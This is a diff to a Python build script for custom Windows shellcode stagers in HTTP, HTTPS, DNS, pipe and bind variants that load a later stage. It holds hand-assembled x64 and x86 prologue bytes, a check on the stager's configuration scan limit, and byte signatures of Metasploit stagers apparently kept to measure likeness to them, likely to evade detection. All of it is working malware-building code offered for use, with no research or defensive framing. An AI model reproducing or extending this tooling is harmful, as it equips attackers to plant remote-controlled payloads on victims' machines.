@@ -10,15 +10,22 @@ manifest.txt.
 
     x64:  58                 pop rax           the launcher's return address,
           48 83 E4 F0        and rsp, -16      kept while the stack is lined
-          50                 push rax          up for WinINet (the launcher's
-          E8 xx xx xx xx     call stg_entry    alignment is not ours to choose)
-          C3                 ret
-    x86:  E8 xx xx xx xx     call stg_entry    (no alignment on x86; the call
-          C2 04 00           ret 4             puts a return address in front of
-                                               whatever the launcher pushed,
-                                               and stg_entry only compares
-                                               its argument with the re-entry
-                                               magic)
+          48 8D 0D 0A 00 00  lea rcx,[rip+10]  up for WinINet; rcx = where the
+          00                                  code begins, the entry's argument
+          50                 push rax
+          50                 push rax
+          E8 xx xx xx xx     call stg_entry
+          C2 08 00           ret 8
+    x86:  E8 00 00 00 00     call $+5
+          58                 pop eax
+          83 C0 10           add eax, 16       eax = where the code begins
+          50                 push eax
+          E8 xx xx xx xx     call stg_entry
+          83 C4 04           add esp, 4        __cdecl: the caller cleans
+          C2 04 00           ret 4             as a thread's __stdcall entry does
+
+(prologue() below assembles both, and stager.h says why the entry gets an
+argument instead of working out an address of its own.)
 
 A build is red when
   - the object breaks a rule of the extraction (coff.py): a relocation that
@@ -42,6 +49,7 @@ differ from MSVC's. exit 0 = every blob written and clean, 1 = not.
 """
 import argparse
 import hashlib
+import re
 import shutil
 import struct
 import subprocess
@@ -63,25 +71,52 @@ PROTOS = {"http": ("STG_PROTO_HTTP", "x64 x86"), "https": ("STG_PROTO_HTTPS", "x
 # the file core.c includes for each protocol (https is http.c once more)
 SOURCE = {"http": "http.c", "https": "http.c", "dns": "dns.c", "pipe": "pipe.c", "bind": "bind.c"}
 ENTRY = {"x64": ["stg_entry"], "x86": ["_stg_entry", "stg_entry", "_stg_entry@4"]}
-# what stands in front of the code and behind the call: (front, back)
-#   x64: pop rax / and rsp,-16 / push rax / push rax / call / ret 8. The
-#        thread starts with the one return address on the stack (rsp % 16 ==
-#        8). At a function's first instruction rsp % 16 has to be 8 again -
-#        the caller's rsp is 16-aligned and the call pushed the address - so
-#        the call happens with rsp % 16 == 0, on a second copy of the return
-#        address (the first one is the way back: ret 8 pops it and steps
-#        over the copy, and the launcher has its stack as it left it). A
-#        first version called with rsp % 16 == 8: the entry ran with it == 0
-#        and the first Win32 call that used an aligned SSE load of the stack
-#        (movaps in ntdll!RtlDosApplyFileIsolationRedirection_Ustr, inside
-#        LoadLibraryA) faulted with 0xc0000005.
-#   x86: call / ret 4. The thread starts with [esp] = the launcher's return
-#        address and [esp+4] = its argument; stg_entry is __cdecl with one
-#        argument, which the call makes the launcher's return address (it is
-#        compared with the re-entry magic and with nothing else), and the
-#        ret 4 hands the launcher its stack the way a thread's __stdcall
-#        entry does.
-PROLOGUE = {"x64": (b"\x58\x48\x83\xE4\xF0\x50\x50", b"\xC2\x08\x00"), "x86": (b"", b"\xC2\x04\x00")}
+def prologue(arch, entry):
+    """what stands in front of the code: a call to the entry at `entry`
+    (REL32), with where the code begins as its one argument, and behind the
+    call the way back to whoever started the thread - for the cases that end
+    with a number instead of the stage. The constants in it are worked out
+    from the lengths of its parts, never typed.
+
+    x64 (22 bytes): pop rax / and rsp,-16 / lea rcx,[rip+n] / push rax /
+      push rax / call / ret 8. The thread starts with the one return address
+      on the stack (rsp % 16 == 8). At a function's first instruction
+      rsp % 16 has to be 8 again - the caller's rsp is 16-aligned and the
+      call pushed the address - so the call happens with rsp % 16 == 0, on a
+      second copy of the return address (the first one is the way back: ret 8
+      pops it and steps over the copy, and the launcher has its stack as it
+      left it). A first version called with rsp % 16 == 8: the entry ran with
+      it == 0 and the first Win32 call that used an aligned SSE load of the
+      stack (movaps in ntdll!RtlDosApplyFileIsolationRedirection_Ustr, inside
+      LoadLibraryA) faulted with 0xc0000005.
+    x86 (21 bytes): call $+5 / pop eax / add eax,n / push eax / call /
+      add esp,4 / ret 4. The thread starts with [esp] = the launcher's return
+      address and [esp+4] = its argument. The prologue pushes the argument of
+      its own, stg_entry is __cdecl and leaves it, the add esp,4 takes it off
+      again, and the ret 4 hands the launcher its stack the way a thread's
+      __stdcall entry does (the launcher's argument goes with its return)."""
+    if arch == "x64":
+        post = b"\xC2\x08\x00"                         # ret 8
+        head = b"\x58\x48\x83\xE4\xF0"                 # pop rax ; and rsp,-16
+        total = len(head) + 7 + 1 + 1 + 5 + len(post)  # lea, push, push, call, ret
+        # lea rcx,[rip + disp]: rip is the instruction behind it (head + 7),
+        # and the code begins at `total`
+        pre = head + b"\x48\x8D\x0D" + struct.pack("<i", total - (len(head) + 7)) + b"\x50\x50"
+    else:
+        post = b"\x83\xC4\x04\xC2\x04\x00"             # add esp,4 ; ret 4
+        total = 5 + 1 + 3 + 1 + 5 + len(post)          # call $+5, pop, add, push, call, post
+        # after call $+5 / pop eax, eax is 5: the code begins at `total`
+        pre = b"\xE8\x00\x00\x00\x00\x58\x83\xC0" + bytes([total - 5]) + b"\x50"
+    body = pre + b"\xE8" + struct.pack("<i", entry + len(post)) + post
+    assert len(body) == total
+    return body
+
+
+def scan_limit():
+    """STG_SCAN of stager.h: how far behind the code's first byte the entry
+    looks for the configuration head"""
+    m = re.search(r"^#define\s+STG_SCAN\s+(0x[0-9A-Fa-f]+|\d+)", (HERE / "stager.h").read_text(encoding="utf-8"), re.M)
+    return int(m.group(1), 0) if m else None
 # the Metasploit shellcode the official stagers are made of
 MSF = [bytes.fromhex("fc e8 89 00 00 00 60 89 e5 31 d2 64"),
        bytes.fromhex("fc 48 83 e4 f0 e8 c8 00 00 00 41 51")]
@@ -124,17 +159,12 @@ def make_blob(obj, arch):
     # own offset is enough for that, but it has to sit inside the code
     if entry >= len(code):
         problems.append("stg_entry is at %#x, past the end of the code" % entry)
-    # What is behind stg_entry is its way back to whoever started the thread,
-    # for the cases that end with a number instead of the stage (no
+    # What stands behind stg_entry is its way back to whoever started the
+    # thread, for the cases that end with a number instead of the stage (no
     # configuration, kernel32 not found): the launcher called the first byte
     # the way a thread is called, and this returns exactly as that call
-    # expects (PROLOGUE above has the two, instruction by instruction).
-    # rel32: the entry sits `post` bytes + its own offset behind the end of
-    # the call, the part of the prologue in front of the call being on both
-    # sides of that difference
-    pre, post = PROLOGUE[arch]
-    prologue = pre + b"\xE8" + struct.pack("<i", entry + len(post)) + post
-    return bytes(prologue) + bytes(code), problems, r, entry
+    # expects (prologue() above has the two, instruction by instruction).
+    return prologue(arch, entry) + bytes(code), problems, r, entry
 
 
 def shingles(b, n=4):
@@ -166,6 +196,18 @@ def main():
     work.mkdir(parents=True, exist_ok=True)
     protos = a.protos or [p for p, (_d, archs) in PROTOS.items()
                           if a.arch in archs and (HERE / SOURCE[p]).exists()]
+
+    # the head follows the code, so the entry's scan (stager.h, STG_SCAN) has
+    # to reach past the wall - and it must not reach past the blob's first
+    # page either, or a blob without a head would read outside its allocation
+    scan = scan_limit()
+    if scan is None:
+        print("stager.h does not define STG_SCAN")
+        return 1
+    if scan < a.wall + 4 or scan + 22 > 4096:
+        print("stager.h's STG_SCAN (%#x) against the wall of %d: it has to be at least the wall + 4 and at most 4096 - 22"
+              % (scan, a.wall))
+        return 1
 
     blobs, bad, report = {}, 0, []
     for proto in protos:
